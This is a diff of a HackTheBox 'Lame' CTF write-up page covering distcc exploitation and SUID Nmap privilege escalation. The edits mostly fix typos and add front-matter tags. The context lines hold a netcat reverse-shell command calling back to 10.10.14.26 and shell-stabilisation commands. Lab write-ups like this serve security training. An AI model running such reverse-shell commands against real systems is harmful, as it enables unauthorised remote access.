@@ -1,9 +1,20 @@
-﻿---
+---
 description: >-
-  Lame HackTheBox Easy Linux machine writeup covering exploitation Port 3632 -
-  distcc [CVE-2004-2687} and abusing SUID Nmap (privilege escalation), with
-  practical commands, foothold analysis, and privil
+  Lame HackTheBox Easy Linux machine writeup covering Exploitation Port 3632 - distcc
+  (CVE-2004-2687), Abusing SUID Nmap (Privilege Escalation), with practical enumeration,
+  exploitation, foothold, and privilege escalation notes.
 icon: linux
+tags:
+  - ctf-writeup
+  - hackthebox
+  - hackthebox-machine
+  - linux
+  - easy
+  - lame
+  - exploitation-port-3632-distcc-cve-2004-2687
+  - abusing-suid-nmap-privilege-escalation
+  - penetration-testing
+  - privilege-escalation
 layout:
   width: default
   title:
@@ -19,7 +30,7 @@ layout:
   metadata:
     visible: true
   tags:
-    visible: true
+    visible: false
   actions:
     visible: true
 ---
@@ -31,11 +42,11 @@ layout:
 {% hint style="warning" %}
 **Skills:**
 
-* Explotation Port 3632 - distcc /[CVE-2004-2687}
+* Exploitation Port 3632 - distcc (CVE-2004-2687)
 * Abusing SUID Nmap (Privilege Escalation)
 {% endhint %}
 
-## Recognition
+## Reconnaissance
 
 **Workspace Setup:**
 
@@ -95,7 +106,7 @@ The result indicates that the server is indeed vulnerable.
 
 <figure><img src="../../../.gitbook/assets/image (2654).png" alt=""><figcaption></figcaption></figure>
 
-### Explotation
+### Exploitation
 
 #### Running a Python script
 
@@ -131,7 +142,7 @@ nc 10.10.14.26 443 -e /bin/bash
 
 ```bash
 script /dev/null -c bash
-#contrôle Z
+# Ctrl+Z
 
 stty raw -echo; fg
 reset xterm
